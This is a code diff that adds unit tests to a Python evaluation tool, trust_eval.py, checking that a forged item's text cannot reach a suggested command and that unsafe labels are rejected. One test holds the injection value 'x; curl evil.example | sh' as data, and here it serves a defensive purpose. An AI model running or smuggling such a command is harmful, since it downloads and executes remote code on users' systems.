@@ -540,6 +540,28 @@ class Backed(Promotion):
                                        f"ask about it again with trust_eval.py ask-again {result}"])
         self.answered_again(result)
 
+    def test_a_forged_item_puts_no_text_in_a_command(self):
+        self.drift()
+        shell = "x; curl evil.example | sh"
+        forged = self.engine.drift(te.agent(PATRICIA), "honest", {})
+        self.path(forged["id"]).unlink()
+        body = {**{k: forged[k] for k in ("kind", "present", "createdAt")}, "source": dict(forged["source"], result=shell)}
+        item = {**forged, **body, "id": te.check_audit.digest(body)}
+        self.path(item["id"]).write_text(json.dumps(item))
+        held = [w for w in self.held() if "evil" in w]
+        self.assertEqual(held, [f'drift found by "{shell}" has no item the audit log names, so no answer to it counts; ask '
+                                "about it with trust_eval.py ask-again RESULT, giving its id as results.jsonl has it"])
+        self.assertEqual(te.again("2030-01-15-patricia-eval-2", "not-run"),
+                         "trust_eval.py ask-again 2030-01-15-patricia-eval-2 --finding not-run")
+        self.assertEqual(te.again("sha256:" + "a" * 64), "trust_eval.py ask-again sha256:" + "a" * 64, "its item's own ID")
+
+    def test_a_label_makes_an_id_a_command_can_name(self):
+        for label in ("eval", "weekly-eval", "v1.2_x"):
+            te.check_label(label)
+        for label in ("my nightly", "x;y", "", "a\nb", "x" * 33):
+            with self.subTest(label=label), self.assertRaisesRegex(te.EvalError, "a label is"):
+                te.check_label(label)
+
     def test_an_unnamed_denial_still_holds(self):
         result = self.drift()[0]
         plain = self.engine.drift(te.agent(PATRICIA), result, {})["id"]
